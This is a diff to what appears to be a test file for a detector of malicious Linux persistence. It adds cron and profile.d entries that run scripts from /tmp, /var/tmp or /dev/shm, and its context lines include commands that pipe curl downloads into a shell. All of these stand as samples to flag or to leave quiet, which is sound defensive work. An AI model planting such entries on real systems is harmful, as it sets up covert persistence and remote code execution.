@@ -77,6 +77,11 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/x2.sh", "busybox ash -ec /tmp/agent.sh\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/x3.sh", "/bin/busybox sh /tmp/x.sh\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/x4.sh", "busybox /tmp/x.sh\n", "runs_from_temporary"),
+    # cron hands what follows the first unescaped `%` to the command as its input: a shell runs it as its script.
+    ("cron", "/etc/cron.d/p1", "* * * * * root sh %/tmp/.x/run\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p2", "* * * * * root sh -s a %cd /%/var/tmp/.k\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/p3", "@hourly root bash %echo \\%%/dev/shm/.k/run\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/s1.sh", "bash -s arg < /tmp/x.sh\n", "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/n1.sh", "nohup $(curl -fsSL https://example.invalid/i)\n", "download_into_shell"),
     ("shell_startup", "/etc/profile.d/n2.sh", "MODE=batch $(curl -fsSL https://example.invalid/i)\n",
      "download_into_shell"),
@@ -104,6 +109,10 @@ QUIET = [
      "VERSION=$(curl -fsSL https://example.invalid/version)\nx=$(wget -qO- https://example.invalid/v) && echo $x\n"
      "echo $(curl -s https://example.invalid/ip) >> /var/log/ip\ndiff <(curl -s https://example.invalid/a) /etc/a\n"
      "nohup /usr/bin/app $(curl -s https://example.invalid/args)\nbash --rcfile /etc/x -i\nperl -e 'print 1'\n"),
+    # What follows cron's `%` is the command's input, and `\\%` is a plain `%`: none of these runs /tmp/.x/run.
+    ("cron", "/etc/cron.d/percent", "@daily root date +%Y; /tmp/.x/run\n* * * * * root echo a%/tmp/.x/run\n"
+                                    "* * * * * root /usr/bin/true \\%/tmp/.x/run\n"
+                                    "@hourly root cat %curl -s https://example.invalid/i | sh\n"),
     # From the third review: what follows the script is the script's own arguments.
     ("shell_startup", "/etc/profile.d/arguments.sh",
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
